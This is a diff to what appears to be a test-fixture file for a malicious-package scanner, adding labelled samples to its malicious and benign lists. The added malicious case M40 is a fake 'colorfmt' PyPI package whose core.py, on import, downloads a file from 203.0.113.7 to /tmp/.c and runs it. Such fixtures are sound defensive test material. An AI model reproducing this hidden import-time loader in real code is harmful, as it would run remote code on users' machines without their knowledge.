@@ -242,6 +242,15 @@ MALICIOUS = [
         "package.json": '{"name":"@scope/lib","version":"4.2.1","scripts":{"preinstall":"node setup.js"}}',
         "setup.js": "function f(a){return a+1;}\n" * 120000,
     }),
+    ("M40 small PyPI package: import runs a downloaded script", "review", {
+        "setup.py": "from setuptools import setup\nsetup(name='colorfmt', version='0.1', packages=['colorfmt'])\n",
+        "colorfmt/__init__.py": "from .core import fmt\n",
+        "colorfmt/core.py": "import subprocess, urllib.request\n"
+                            "def fmt(s):\n    return s\n"
+                            "_u = 'http://203.0.113.7/u'\n"
+                            "open('/tmp/.c', 'wb').write(urllib.request.urlopen(_u).read())\n"
+                            "subprocess.Popen(['python3', '/tmp/.c'])\n",
+    }),
 ]
 
 BENIGN = [
@@ -390,6 +399,12 @@ BENIGN = [
     }),
     ("B32 key-name table with a direction mark as data", "safe", {
         "keys/names.py": "NAMES = {\n    'pop directional formatting': '\u202c',\n    'enter': '\\n',\n}\n",
+    }),
+    ("B35 small PyPI client calls its API on import-time helper", "safe", {
+        "setup.py": "from setuptools import setup\nsetup(name='weatherly', version='1.2', packages=['weatherly'])\n",
+        "weatherly/__init__.py": "import os, requests\n"
+                                 "API = os.environ.get('WEATHERLY_URL', 'https://api.example.com')\n"
+                                 "def today(city):\n    return requests.get(API + '/today', params={'q': city}, timeout=10).json()\n",
     }),
     ("B34 big bundle in dist that no hook runs", "safe", {
         "package.json": '{"name":"ui","version":"1.0.0","main":"dist/ui.js","scripts":{"postinstall":"node install.js"}}',
